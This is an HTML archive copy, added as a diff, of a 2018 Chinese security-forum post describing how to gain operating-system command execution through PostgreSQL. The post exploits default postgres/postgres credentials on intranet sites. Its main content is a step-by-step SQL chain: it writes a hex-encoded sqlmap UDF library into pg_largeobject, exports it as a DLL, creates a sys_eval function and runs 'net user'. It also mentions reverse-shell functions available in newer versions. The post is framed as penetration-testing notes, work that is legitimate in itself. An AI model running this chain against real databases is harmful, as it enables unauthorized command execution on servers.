@@ -1,0 +1,157 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Postgresql数据库命令执行</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Postgresql数据库命令执行</h1>
+
+<div class="meta">
+
+作者：qeace
+
+<br>
+
+发布时间：2018-03-30 20:53:09
+
+<br>
+
+浏览：5974
+
+&nbsp;&nbsp;
+
+评论：13
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Postgresql数据库命令执行</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2018-03-30 20:53:09</span>
+<span class="meta_comments"><a href="articles-44955.html#comments">13</a></span>
+                        <span class="meta_author"><a href="members-profile-9013.html" title="qeace" rel="author" class="article-meta-data"><i class="fa fa-user"></i>qeace</a></span>
+                        <span class="meta_eyes">5974</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+0x01&nbsp;&nbsp;postgres简介<br>
+&nbsp; &nbsp;&nbsp; &nbsp;Postgres(以下或简称 pg)在国内并不常见，而在国外的流行程度却不下 mysql。最近在内网做渗透测试的时候兄弟们发现了很多网站是postgresql的数据库，默认口令为postgres postgres。从web段都没有拿到权限，所以研究了一下pg的命令执行。<br>
+0x02&nbsp;&nbsp;pg命令执行<br>
+&nbsp; &nbsp;&nbsp;&nbsp;Pg的命令执行有点类似于mysql的udf提权都是要上传dll文件，其实整个过程都与udf提取相似。<br>
+&nbsp; &nbsp;&nbsp;&nbsp;1.查询oid，oid为当前对象大数据的标识符，我们要利用这个存储UDF文件内容。<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/1804021043db9b13ac3ffae55a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/1804021043db9b13ac3ffae55a.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp;&nbsp;2.oid与上面保持一致，等于变相清空”页面”，不要干扰库的生成<br>
+&nbsp; &nbsp;&nbsp;&nbsp;delete from pg_largeobject where loid=1596054;<br>
+&nbsp; &nbsp;&nbsp;&nbsp;3.把16进制的so文件塞进去（根据版本可以在sqlmap下找到so文件大概位置在sqlmap-master\sqlmap-master\udf\postgresql\windows\32）<br>
+&nbsp; &nbsp;&nbsp;&nbsp;insert into pg_largeobject (loid,pageno,data) values(1596054, 0, decode(‘7F454CXXXXXXXXX000’, ‘hex’));<br>
+&nbsp; &nbsp;&nbsp;&nbsp;现将dll文件转化为16进制的编码然后在写入进去，转化为16进制的文件太大，不能一次插入进去所以得分几次。写了一个脚本把它分文4次插入，把生成好的四句insert在命令行中执行。<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/1804021043df2856944cb69ceb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/1804021043df2856944cb69ceb.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp;&nbsp;4. 导出dll<br>
+&nbsp; &nbsp;&nbsp;&nbsp;SELECT lo_export(1596054, 'monkey.dll');<br>
+&nbsp; &nbsp;&nbsp;&nbsp;5. 创建函数<br>
+&nbsp; &nbsp;&nbsp;&nbsp;CREATE OR REPLACE FUNCTION sys_eval(text) RETURNS text AS 'monkey.dll', 'sys_eval' LANGUAGE C RETURNS NULL ON NULL INPUT IMMUTABLE;<br>
+&nbsp; &nbsp;&nbsp;&nbsp;6. 命令执行<br>
+&nbsp; &nbsp;&nbsp;&nbsp;select sys_eval('net user');<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/1804021043371288d9272e35fb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/1804021043371288d9272e35fb.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp;&nbsp;由于版本是8.2的网上流传的dll都没有反弹shell的函数，9以上的版本都存在反弹shell的函数，以后遇到可以试一试方法基本都差不多，所以只能做到这里。这个命令执行的权限也只是pg的权限，限制还是有点大。<br>
+&nbsp; &nbsp;&nbsp;&nbsp;自评TCV：1 <br>
+&nbsp; &nbsp;&nbsp;&nbsp;<font color="DarkOrange">&nbsp; &nbsp;之前也是在项目上碰到过，在tools也查到了一些资料 ，整合了一下才有此文，不足之处还请见谅。</font></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/90/13_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-9013.html"><span>qeace</span></a><span class="posts">13篇文章</span><span class="posts">242篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">低调求发展</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
